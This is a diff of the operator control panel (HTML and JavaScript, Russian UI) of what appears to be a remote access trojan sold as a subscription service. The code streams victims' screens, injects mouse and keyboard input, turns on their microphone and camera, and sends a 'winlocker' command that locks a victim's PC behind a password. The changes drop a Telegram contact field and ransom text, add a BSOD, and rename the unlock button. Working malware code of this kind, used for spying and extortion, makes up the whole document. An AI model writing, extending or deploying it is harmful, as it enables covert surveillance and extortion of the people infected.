@@ -173,10 +173,8 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <div style="font-size:11px; margin-top:8px;">ПК не выбран</div>
       </div>
       
-      <!-- Тут мы будем рисовать картинку и курсор поверх нее -->
       <canvas id="screenCanvas" style="display:none; max-width:100%; max-height:100%; object-fit:contain;"></canvas>
       
-      <!-- Скрытый инпут для клавиатуры -->
       <input type="text" id="hiddenKeyboardInput" style="position:absolute; top:0; left:0; width:1px; height:1px; opacity:0; pointer-events:none;" autocomplete="off">
     </div>
   </div>
@@ -297,19 +295,14 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   <div class="win-body" style="overflow-y:auto;">
     <fieldset>
       <legend>Настройки винлокера</legend>
-      <p class="effect-desc">Блокирует экран жертвы с анимацией черепа.</p>
-      <label style="margin-top:12px;">Текст для жертвы</label>
-      <textarea id="lock_text" style="width:100%; height:120px; background:rgba(0,0,0,0.5); color:#fff; border:1px solid var(--border); padding:12px; font-family:var(--font-mono); resize:vertical; border-radius:6px; outline:none; margin-bottom:12px;">[ СИСТЕМА ЗАБЛОКИРОВАНА ]</textarea>
+      <p class="effect-desc">Блокирует экран жертвы с анимацией, BSOD и вводом пароля. Пароль вводится ниже — он же будет требован у жертвы.</p>
       
-      <label>Пароль для разблокировки</label>
+      <label style="margin-top:12px;">Пароль для разблокировки</label>
       <input type="text" id="lock_pass" class="xp-inp" value="123" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
-
-      <label>Telegram (для связи)</label>
-      <input type="text" id="lock_tg" class="xp-inp" value="@KARA_Lock" style="margin-bottom:12px; padding:10px; width:100%; background:rgba(0,0,0,0.5); border:1px solid var(--border); border-radius:6px; color:#fff;">
 
       <div style="display:flex;gap:12px;">
         <button class="xp-btn danger" onclick="sendLocker()">Заблокировать</button>
-        <button class="xp-btn" onclick="sendCmd('unlock_pc')">Разблокировать</button>
+        <button class="xp-btn" onclick="sendCmd('unlock_pc')">Kill клиент</button>
       </div>
     </fieldset>
   </div>
@@ -559,7 +552,6 @@ var lastFrameTime = 0, frameCount = 0, currentFps = 0;
 var pingTimer = null;
 window.__micNextTime = 0;
 
-// КУРСОР
 var cursorX = 0, cursorY = 0;
 var screenCanvas = null;
 var screenCtx = null;
@@ -711,9 +703,8 @@ function connectWs(){
   try {
     var proto = location.protocol === 'https:' ? 'wss:' : 'ws:';
     ws = new WebSocket(proto + '//' + location.host + '/ws/admin');
-    
-    ws.binaryType = 'blob'; 
-    
+    ws.binaryType = 'blob';
+
     ws.onopen = function(){
       if (status) { status.innerText = 'Online'; status.style.color = 'var(--green)'; }
       if (pingTimer) clearInterval(pingTimer);
@@ -759,10 +750,8 @@ function handleBin(ab){
 
   if (head.indexOf('SCREEN:') === 0) {
     var blob = new Blob([ab.slice(7)], {type:'image/jpeg'});
-    
     screenCanvas = $('screenCanvas');
     if (!screenCanvas) return;
-    
     if (!screenCtx) {
         screenCtx = screenCanvas.getContext('2d');
         screenCanvas.addEventListener('mousemove', function(e) {
@@ -770,10 +759,7 @@ function handleBin(ab){
             var rect = screenCanvas.getBoundingClientRect();
             cursorX = Math.round((e.clientX - rect.left) / rect.width * screenCanvas.width);
             cursorY = Math.round((e.clientY - rect.top) / rect.height * screenCanvas.height);
-            if (lastBmp) {
-                screenCtx.drawImage(lastBmp, 0, 0);
-                drawCursor();
-            }
+            if (lastBmp) { screenCtx.drawImage(lastBmp, 0, 0); drawCursor(); }
         });
         screenCanvas.addEventListener('mousedown', function(e) {
             if (!currentClient) return;
@@ -793,19 +779,16 @@ function handleBin(ab){
             wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'scroll', button: scroll } });
         }, { passive: false });
     }
-
     if (window.createImageBitmap) {
       createImageBitmap(blob).then(function(bmp){
         lastBmp = bmp;
         if (screenCanvas.width !== bmp.width) { screenCanvas.width = bmp.width; screenCanvas.height = bmp.height; }
         screenCtx.drawImage(bmp, 0, 0);
         drawCursor();
-        
         screenCanvas.style.display = 'block';
         var ns = $('noSignal'); if (ns) ns.style.display = 'none';
       }).catch(function(){});
     }
-    
     frameCount++; updateFpsDisplay();
     return;
   }
@@ -833,7 +816,6 @@ function handleBin(ab){
       if (i16.length === 0) return;
       var f32 = new Float32Array(i16.length);
       for (var j = 0; j < i16.length; j++) f32[j] = i16[j] / 32768.0;
-
       var buf = audioCtx.createBuffer(1, f32.length, 44100);
       buf.getChannelData(0).set(f32);
       var src = audioCtx.createBufferSource();
@@ -908,9 +890,7 @@ window.sendCmd = function(cmd, cid){
 window.sendLocker = function(){
   if (!requireClient()) return;
   var pwd = $('lock_pass') ? $('lock_pass').value : '123';
-  var txt = $('lock_text') ? $('lock_text').value : 'Locked';
-  var tg = $('lock_tg') ? $('lock_tg').value : '@KARA_Lock';
-  sendCmd('lock_pc ' + pwd + '|||' + txt + '|||' + tg);
+  sendCmd('lock_pc ' + pwd);
 };
 
 window.toggleCam = function(btn) {
@@ -950,7 +930,6 @@ window.toggleMic = function(btn){
   if (!audioCtx) {
     try {
       audioCtx = new (window.AudioContext || window.webkitAudioContext)({ latencyHint: 'interactive', sampleRate: 44100 });
-      console.log('[MIC] AudioContext sampleRate =', audioCtx.sampleRate);
     } catch(e){ console.error('AudioContext error', e); return; }
   }
   if (isMicPlaying) {
@@ -964,7 +943,6 @@ window.toggleMic = function(btn){
     window.__micNextTime = 0;
     wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
     if (btn) { btn.classList.add('active'); btn.innerText = '🎤 Слушать ВКЛ'; }
-    console.log('[MIC] started, waiting for chunks...');
   }
 };
 
@@ -1052,7 +1030,6 @@ window.selectClient = function(id, name){
   currentClient = id;
   setText('targetName', name || id);
   setText('comp_target', name || id);
-  
   var canvasEl = $('screenCanvas');
   if (canvasEl) {
     var cctx = canvasEl.getContext('2d');
@@ -1114,7 +1091,6 @@ function loadAdminUsers(){
   var tbody = $('adminUserBody'); 
   if (!tbody) return;
   tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--text-muted); padding:20px;">Загрузка...</td></tr>';
-  
   fetch('/get_users', { cache: 'no-store' })
     .then(function(r){ 
       if (!r.ok) return r.text().then(function(t){ throw new Error(r.status + ': ' + t); });
@@ -1130,16 +1106,13 @@ function loadAdminUsers(){
         var tr = document.createElement('tr');
         var expStr = u.expires_at ? new Date(u.expires_at).toLocaleString() : 'Lifetime';
         var statusStr = u.banned ? '<span style="color:var(--red)">Banned</span>' : '<span style="color:var(--green)">Active</span>';
-        
         tr.innerHTML = '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(u.username) + '</td>' +
                        '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + escapeHtml(u.role||'') + '</td>' +
                        '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + expStr + '</td>' +
                        '<td style="padding:10px; border-bottom:1px solid rgba(255,255,255,0.05);">' + statusStr + '</td>';
-        
         var tdAct = document.createElement('td'); 
         tdAct.style.padding = '10px'; 
         tdAct.style.borderBottom = '1px solid rgba(255,255,255,0.05)';
-        
         function mkBtn(label, action, amount, isDanger){
           var b = document.createElement('button'); 
           b.className = 'xp-btn ' + (isDanger ? 'danger' : ''); 
@@ -1148,12 +1121,10 @@ function loadAdminUsers(){
           b.onclick = function(){ adminAction(u.username, action, amount); };
           return b;
         }
-        
         tdAct.appendChild(mkBtn(u.banned ? 'Unban' : 'Ban', u.banned ? 'unban' : 'ban', 0, u.banned ? false : true));
         tdAct.appendChild(mkBtn('+30d', 'add_days', 30, false));
         tdAct.appendChild(mkBtn('-30d', 'remove_days', 30, true));
         tdAct.appendChild(mkBtn(u.role === 'admin' ? 'Demote' : 'Promote', u.role === 'admin' ? 'remove_admin' : 'make_admin', 0, false));
-        
         tr.appendChild(tdAct); 
         tbody.appendChild(tr);
       });
@@ -1201,7 +1172,6 @@ window.submitShare = function() {
   var target = $('shareTargetName').value.trim();
   if (!target) return alert('Введи ник друга!');
   if (!window.shareClientId) return alert('Ошибка выбора ПК');
-  
   fetch('/share_client', {
     method: 'POST',
     headers: {'Content-Type':'application/json'},
